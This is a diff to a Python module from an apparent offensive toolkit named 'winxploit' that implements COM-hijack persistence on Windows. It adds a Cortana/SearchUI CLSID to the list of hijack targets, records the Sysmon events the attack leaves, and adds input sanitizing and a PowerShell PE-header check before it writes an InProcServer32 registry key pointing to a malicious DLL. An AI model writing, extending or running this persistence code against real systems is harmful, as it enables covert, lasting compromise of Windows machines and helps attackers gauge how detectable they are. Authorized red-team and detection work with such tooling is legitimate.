@@ -56,6 +56,7 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.locale import sanitize_command_arg
 
 # ---------------------------------------------------------------------------
 # Well-known hijackable CLSIDs
@@ -102,6 +103,11 @@ _HIJACKABLE_CLSIDS: dict[str, dict[str, str]] = {
         "description": "Background Intelligent Transfer Service manager",
         "trigger": "Any BITS job creation/query",
     },
+    "{0A29FF9E-7F9C-4437-8B11-F424491E3931}": {
+        "name": "Cortana Runtime",
+        "description": "Cortana/SearchUI runtime class -- loaded by SearchUI.exe",
+        "trigger": "Search UI / Cortana activation (logon, search bar click)",
+    },
 }
 
 
@@ -140,7 +146,8 @@ class COMHijackPersistence(BaseModule):
     required_access = RequiredAccess.LOCAL_SHELL
     opsec_rating = OpsecRating.LOW
     opsec_artifacts = [
-        "Registry key creation under HKCU/HKLM CLSID (Sysmon Event ID 13)",
+        "Registry key/value creation under HKCU/HKLM CLSID (Sysmon Event ID 12/13)",
+        "DLL file on disk (Sysmon Event ID 11)",
         "Module load of malicious DLL (Sysmon Event ID 7)",
     ]
     reliability = Reliability.STABLE
@@ -323,6 +330,14 @@ class COMHijackPersistence(BaseModule):
         dll_path = self.get_option("DLL_PATH")
         scope = str(self.get_option("SCOPE")).lower()
 
+        # Sanitize user-provided inputs to prevent command injection
+        try:
+            dll_path = sanitize_command_arg(dll_path)
+        except ValueError as exc:
+            return ModuleResult.failure(
+                error=f"Input validation failed: {exc}"
+            )
+
         hive = "HKCU" if scope == "user" else "HKLM"
         reg_key = f"{hive}\\Software\\Classes\\CLSID\\{clsid}\\InProcServer32"
         self._reg_key = reg_key
@@ -366,6 +381,26 @@ class COMHijackPersistence(BaseModule):
                     output="\n".join(output_lines),
                 )
             output_lines.append(f"[+] DLL confirmed: {dll_path}")
+
+            # Validate DLL is a valid PE file (check MZ header)
+            output_lines.append("[*] Validating DLL PE header ...")
+            stdout, _, rc = await self._exec(
+                session,
+                f'powershell.exe -NoProfile -Command "'
+                f"$bytes = [System.IO.File]::ReadAllBytes('{dll_path}');"
+                f"if ($bytes.Length -ge 2 -and $bytes[0] -eq 0x4D -and "
+                f"$bytes[1] -eq 0x5A) {{ Write-Output 'VALID_PE' }} "
+                f'else {{ Write-Output \'INVALID_PE\' }}"',
+            )
+            if "INVALID_PE" in stdout.upper():
+                return ModuleResult.failure(
+                    error=f"DLL at {dll_path} is not a valid PE file (missing MZ header)",
+                    output="\n".join(output_lines),
+                )
+            if "VALID_PE" in stdout.upper():
+                output_lines.append("[+] DLL PE header validated (MZ signature present)")
+            else:
+                output_lines.append("[!] Could not validate PE header (proceeding anyway)")
             output_lines.append("")
 
             # Create InProcServer32 key with default value
